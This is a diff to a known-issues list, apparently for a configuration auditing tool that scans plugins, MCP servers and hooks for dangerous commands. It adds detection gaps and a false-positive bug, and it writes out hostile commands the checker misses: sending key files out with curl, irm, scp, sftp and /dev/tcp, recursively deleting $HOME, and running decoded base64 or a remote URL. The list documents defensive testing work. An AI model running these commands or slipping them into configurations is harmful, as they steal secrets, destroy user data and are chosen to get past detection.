@@ -7,8 +7,20 @@ been authorized, so the entries are kept here.
   only. These pass: `curl -d "$(< KEY)"`; `$(... | base64 -d)` as the command itself; `Start-Process -Verb RunAs`
   and `osascript` with administrator privileges; Python that posts `open(KEY)`; a download with `httpx`;
   `uv run python -c`; PHP `eval(file_get_contents(URL))`; and PowerShell that decodes into a variable, or into
-  `[scriptblock]::Create`, and runs that. Fix direction: add a form when it is seen in a real plugin. The check
-  is no sandbox.
+  `[scriptblock]::Create`, and runs that. These pass too:
+  - `irm URL -Method Post -Body (Get-Content KEY)`;
+  - `powershell Remove-Item -Recurse -Force $HOME`, without quotes and without `-Command`;
+  - `Get-ChildItem $HOME | Remove-Item -Recurse -Force`;
+  - `iex` with `FromBase64String` inside `if (...) { }`;
+  - `scp KEY h:`, because a host name of one letter reads as a Windows drive;
+  - `sftp HOST < KEY` and `cat KEY > /dev/tcp/HOST/PORT`;
+  - `echo ~ | xargs rm -rf` and `base64 -d | xargs sh -c`.
+
+  Fix direction: add a form when it is seen in a real plugin. The check is no sandbox.
+
+- [ ] 2026-12-26 — Found in review: `package-unpinned` stops `npx --version` and `uvx --version`, although they run
+  no package. `v0.10.0` does the same, also inside `sh -c`, `cmd /c` and `powershell -c`. Fix direction: in
+  `config_audit._unpinned`, accept a launcher whose only argument is `--version` or `--help`.
 
 - [ ] 2026-12-26 — Found while testing `cmd /c`: `agentsmith audit` and `audit-config` miss a launcher or a shell
   that an MCP server or hook names by an unquoted Windows path, such as `"command": "C:\\nodejs\\npx.cmd"`. The
